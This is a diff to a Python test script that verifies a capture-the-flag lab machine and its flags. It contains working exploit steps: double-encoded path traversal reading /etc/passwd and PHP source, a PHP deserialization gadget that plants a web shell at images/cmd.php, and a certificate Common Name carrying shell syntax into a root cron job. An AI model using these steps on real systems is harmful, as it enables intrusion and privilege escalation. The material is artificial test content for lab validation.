@@ -49,7 +49,8 @@ def verify_manifest_and_challenges() -> None:
         assert expected.startswith("TTP{") and expected.endswith("}")
         assert len(expected[4:-1]) == 16
         assert all(ch in "abcdefghijklmnopqrstuvwxyz234567" for ch in expected[4:-1])
-        challenge_path = TESTS / "challenges" / name / "challenge.md"
+        challenge_dir = TESTS / "challenges" / name
+        challenge_path = next(challenge_dir.glob("*.md"))
         challenge = challenge_path.read_text(encoding="utf-8")
         check(f'answer: "{expected}"' in challenge, f"{name} Challenge answer matches the release Manifest")
     check(len({EXPECTED_WEB, EXPECTED_USER, EXPECTED_ROOT}) == 3, "Web, User and Root Flags are distinct")
@@ -91,7 +92,7 @@ def test_normal_business() -> requests.Session:
           "Double URL decoding exposes the real target /etc/passwd")
 
     source = requests.get(
-        HTTPS + "/includes/img.php?path=..%252f..%252f..%252findex.php",
+        HTTPS + "/includes/img.php?path=..%252findex.php",
         verify=False,
         timeout=15,
     )
@@ -99,7 +100,7 @@ def test_normal_business() -> requests.Session:
           "The image endpoint returns the real PHP source as text")
 
     db_source = requests.get(
-        HTTPS + "/includes/img.php?path=..%252f..%252f..%252fincludes%252fdb_connect.php",
+        HTTPS + "/includes/img.php?path=..%252fincludes%252fdb_connect.php",
         verify=False,
         timeout=15,
     )
@@ -130,13 +131,13 @@ def register_and_activate(session: requests.Session) -> tuple[str, str]:
     session.get(HTTPS + "/register.php", verify=False, timeout=15)
     username = "ci_" + secrets.token_hex(4)
     password = "BroScience-CI-" + secrets.token_hex(5)
-    email = username + "@example.test"
+    email_addr = username + "@example.test"
     before = int(time.time())
     response = session.post(
         HTTPS + "/register.php",
         data={
             "username": username,
-            "email": email,
+            "email": email_addr,
             "password": password,
             "password-confirm": password,
         },
@@ -181,7 +182,7 @@ class AvatarInterface {
     public $imgPath;
 }
 $o = new AvatarInterface();
-$o->tmp = "data://text/plain;base64," . base64_encode($argv[1]);
+$o->tmp = "data://text/plain;base64," . $argv[1];
 $o->imgPath = "/var/www/html/images/cmd.php";
 echo base64_encode(serialize($o));
 '''
@@ -226,8 +227,10 @@ def recover_bill_password(session: requests.Session) -> str:
 
 
 def ssh(password: str, command: str, *, timeout: int = 25, check_result: bool = True) -> subprocess.CompletedProcess[str]:
-    return run([
-        "sshpass", "-p", password,
+    env = os.environ.copy()
+    env["SSHPASS"] = password
+    result = subprocess.run([
+        "sshpass", "-e",
         "ssh",
         "-p", "22",
         "-o", "StrictHostKeyChecking=no",
@@ -236,7 +239,10 @@ def ssh(password: str, command: str, *, timeout: int = 25, check_result: bool = 
         "-o", "ConnectTimeout=8",
         f"bill@{TARGET}",
         command,
-    ], timeout=timeout, check_result=check_result)
+    ], text=True, capture_output=True, timeout=timeout, env=env)
+    if check_result and result.returncode != 0:
+        raise AssertionError(f"SSH command failed: {command}\nstdout={result.stdout[-1200:]}\nstderr={result.stderr[-1200:]}")
+    return result
 
 
 def verify_user_stage(password: str) -> None:
@@ -264,13 +270,16 @@ def verify_root_stage(password: str) -> None:
         check("CN = $(cd ~bill;" in subject_output,
               "The generated certificate preserves the shell syntax in its Common Name")
 
-        run([
-            "sshpass", "-p", password, "scp",
+        env = os.environ.copy()
+        env["SSHPASS"] = password
+        upload = subprocess.run([
+            "sshpass", "-e", "scp",
             "-P", "22",
             "-o", "StrictHostKeyChecking=no",
             "-o", "UserKnownHostsFile=/dev/null",
             str(cert), f"bill@{TARGET}:/home/bill/Certs/broscience.crt",
-        ], timeout=30)
+        ], text=True, capture_output=True, timeout=30, env=env)
+        check(upload.returncode == 0, "Bill can place the short-lived certificate at the cron job's fixed input path")
 
     deadline = time.time() + 150
     rootbash_ready = False
